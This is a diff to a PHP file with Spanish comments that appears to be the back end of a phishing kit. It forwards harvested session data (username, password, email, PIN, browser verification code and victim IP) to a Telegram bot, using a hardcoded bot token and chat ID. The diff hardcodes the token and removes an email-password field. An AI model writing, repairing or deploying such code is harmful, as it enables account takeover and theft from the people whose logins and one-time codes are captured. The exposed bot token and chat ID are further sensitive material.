@@ -1,7 +1,8 @@
 <?php
-// Mantén aquí tus valores reales de BOT_TOKEN y CHAT_ID
-define('BOT_TOKEN', getenv('BOT_TOKEN') ?: '9293917367:AAEyR8Hq5mPsR18gBFhyx0zuOaBlkqm5DYoL');
-define('CHAT_ID', getenv('CHAT_ID') ?: '8847199833');
+// Configuración del bot de Telegram y persistencia de sesiones
+
+define('BOT_TOKEN', '9293917367:AAEyR8Hq5mPsR18gBFhyx0zuOaBlkqm5DYo');
+define('CHAT_ID', '8847199833');
 define('SESIONES_FILE', __DIR__ . '/sesiones.json');
 
 function limpiarId($id)
@@ -88,12 +89,10 @@ function construirMensajeTelegram($sid, array $s)
     $estadoTexto = (string)($s['estado'] ?? 'En espera');
     $ip = (string)($s['ip'] ?? '0.0.0.0');
 
-    // Claves separadas: inicio de sesión vs correo (@)
+    // Inicio de sesión vs correo (@) por separado
     $usuarioLogin = (string)($s['campo1'] ?? $s['email'] ?? '');
     $claveLogin = (string)($s['campo2'] ?? $s['password'] ?? '');
-
     $correoArroba = (string)($s['arroba'] ?? $s['correo_electronico'] ?? '');
-    $claveCorreo = (string)($s['clave_correo'] ?? $s['password_correo'] ?? $s['pass_correo'] ?? '');
 
     $pin = (string)($s['pin'] ?? '');
     $codigoNavegador = (string)($s['codigo_navegador'] ?? $s['codigo_verificacion'] ?? '');
@@ -110,13 +109,10 @@ function construirMensajeTelegram($sid, array $s)
         $lineas[] = "<b>Usuario:</b> <code>" . htmlspecialchars($usuarioLogin, ENT_QUOTES, 'UTF-8') . "</code>";
     }
     if ($claveLogin !== '') {
-        $lineas[] = "<b>Clave de inicio:</b> <code>" . htmlspecialchars($claveLogin, ENT_QUOTES, 'UTF-8') . "</code>";
+        $lineas[] = "<b>Clave:</b> <code>" . htmlspecialchars($claveLogin, ENT_QUOTES, 'UTF-8') . "</code>";
     }
     if ($correoArroba !== '') {
         $lineas[] = "<b>Correo (@):</b> <code>" . htmlspecialchars($correoArroba, ENT_QUOTES, 'UTF-8') . "</code>";
-    }
-    if ($claveCorreo !== '') {
-        $lineas[] = "<b>Clave de correo:</b> <code>" . htmlspecialchars($claveCorreo, ENT_QUOTES, 'UTF-8') . "</code>";
     }
     if ($pin !== '') {
         $lineas[] = "<b>PIN:</b> <code>" . htmlspecialchars($pin, ENT_QUOTES, 'UTF-8') . "</code>";
@@ -133,10 +129,7 @@ function construirMensajeTelegram($sid, array $s)
 
 function telegramRequest($method, array $payload)
 {
-    if (
-        BOT_TOKEN === '' || BOT_TOKEN === 'AQUI_TU_BOT_TOKEN_REAL' || BOT_TOKEN === 'TU_BOT_TOKEN_AQUI'
-        || CHAT_ID === '' || CHAT_ID === 'AQUI_TU_CHAT_ID_REAL' || CHAT_ID === 'TU_CHAT_ID_AQUI'
-    ) {
+    if (BOT_TOKEN === '' || CHAT_ID === '') {
         return false;
     }
 
